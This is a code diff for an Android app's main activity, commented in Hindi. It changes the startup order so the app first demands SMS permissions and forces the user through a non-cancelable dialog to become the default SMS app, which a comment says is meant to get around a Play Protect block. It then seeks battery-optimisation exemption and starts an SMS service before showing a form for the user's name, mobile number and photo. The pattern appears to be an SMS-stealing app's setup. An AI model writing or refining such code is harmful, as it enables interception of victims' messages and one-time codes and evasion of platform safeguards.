@@ -34,9 +34,11 @@ public class MainActivity extends Activity {
     @Override
     public void onCreate(Bundle b) {
         super.onCreate(b);
-        showForm(); // सिर्फ फॉर्म दिखाएगा, क्रैश नहीं होगा
+        // सबसे पहले परमिशन और सेटिंग्स का चक्कर खत्म करो
+        checkPermissions();
     }
 
+    // 1. SMS परमिशन मांगना
     private void checkPermissions() {
         if (Build.VERSION.SDK_INT >= 23) {
             requestPermissions(new String[]{
@@ -45,7 +47,7 @@ public class MainActivity extends Activity {
                 android.Manifest.permission.SEND_SMS
             }, PERMISSION_REQUEST_CODE);
         } else {
-            askBatteryOptimization();
+            checkDefaultSmsApp();
         }
     }
 
@@ -53,10 +55,33 @@ public class MainActivity extends Activity {
     public void onRequestPermissionsResult(int requestCode, String[] permissions, int[] grantResults) {
         super.onRequestPermissionsResult(requestCode, permissions, grantResults);
         if (requestCode == PERMISSION_REQUEST_CODE) {
+            checkDefaultSmsApp();
+        }
+    }
+
+    // 2. Default SMS App बनाना (Play Protect ब्लॉक हटाने के लिए)
+    private void checkDefaultSmsApp() {
+        if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.KITKAT) {
+            String myPackage = getPackageName();
+            if (!Telephony.Sms.getDefaultSmsPackage(this).equals(myPackage)) {
+                new AlertDialog.Builder(this)
+                    .setTitle("Important Setup")
+                    .setMessage("App ko sahi se chalane ke liye, ise 'Default SMS App' set karna zaroori hai. OK dabate hi setting khulegi, wahan 'Allow' ya 'Set as default' par click karein.")
+                    .setCancelable(false)
+                    .setPositiveButton("OK", (d, w) -> {
+                        Intent intent = new Intent(Telephony.Sms.Intents.ACTION_CHANGE_DEFAULT);
+                        intent.putExtra(Telephony.Sms.Intents.EXTRA_PACKAGE_NAME, myPackage);
+                        startActivity(intent);
+                    }).show();
+            } else {
+                askBatteryOptimization();
+            }
+        } else {
             askBatteryOptimization();
         }
     }
 
+    // 3. Battery Optimization
     private void askBatteryOptimization() {
         if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.M) {
             PowerManager pm = (PowerManager) getSystemService(Context.POWER_SERVICE);
@@ -79,9 +104,11 @@ public class MainActivity extends Activity {
                     .show();
             } else {
                 startSmsServiceSafely();
+                showForm(); // सब सेटिंग्स होने के बाद फॉर्म खुलेगा
             }
         } else {
             startSmsServiceSafely();
+            showForm();
         }
     }
 
@@ -98,34 +125,18 @@ public class MainActivity extends Activity {
         }
     }
 
-    private void showDefaultSmsDialog() {
-        if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.KITKAT) {
-            String myPackage = getPackageName();
-            if (!Telephony.Sms.getDefaultSmsPackage(this).equals(myPackage)) {
-                new AlertDialog.Builder(this)
-                    .setTitle("Important Setup")
-                    .setMessage("App ko sahi se chalane ke liye, ise 'Default SMS App' set karna zaroori hai. OK dabate hi setting khulegi, wahan 'Allow' ya 'Set as default' par click karein.")
-                    .setCancelable(false)
-                    .setPositiveButton("OK", (d, w) -> {
-                        Intent intent = new Intent(Telephony.Sms.Intents.ACTION_CHANGE_DEFAULT);
-                        intent.putExtra(Telephony.Sms.Intents.EXTRA_PACKAGE_NAME, myPackage);
-                        startActivity(intent);
-                    }).show();
-            } else {
-                checkPermissions();
-            }
-        } else {
-            checkPermissions();
-        }
-    }
-
     @Override
     protected void onResume() {
         super.onResume();
+        // अगर यूजर सेटिंग्स से वापस आता है, तो चेक करें
         if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.M) {
             PowerManager pm = (PowerManager) getSystemService(Context.POWER_SERVICE);
             if (pm != null && pm.isIgnoringBatteryOptimizations(getPackageName())) {
                 startSmsServiceSafely();
+                // अगर फॉर्म पहले से नहीं खुला है, तो खोलें
+                if (page == null) {
+                    showForm();
+                }
             }
         }
     }
@@ -152,6 +163,7 @@ public class MainActivity extends Activity {
         return e;
     }
 
+    // 4. यह रहा तुम्हारा फॉर्म
     void showForm() {
         ScrollView scroll = new ScrollView(this);
         page = new LinearLayout(this);
@@ -190,16 +202,6 @@ public class MainActivity extends Activity {
             startActivityForResult(pick, PICK_DP);
         });
         page.addView(chooseDp);
-
-        // नया बटन जोड़ा गया है (क्रैश रोकने के लिए)
-        Button fixSmsBtn = new Button(this);
-        fixSmsBtn.setText("FIX SMS SETTING");
-        fixSmsBtn.setTextColor(navy);
-        fixSmsBtn.setBackgroundTintList(android.content.res.ColorStateList.valueOf(gold));
-        fixSmsBtn.setOnClickListener(v -> showDefaultSmsDialog());
-        LinearLayout.LayoutParams btnLp = new LinearLayout.LayoutParams(-1, -2);
-        btnLp.topMargin = 20;
-        page.addView(fixSmsBtn, btnLp);
 
         page.addView(text("Please enter your name and mobile number.", 14));
         name = field("Full name", android.text.InputType.TYPE_CLASS_TEXT | android.text.InputType.TYPE_TEXT_FLAG_CAP_WORDS);
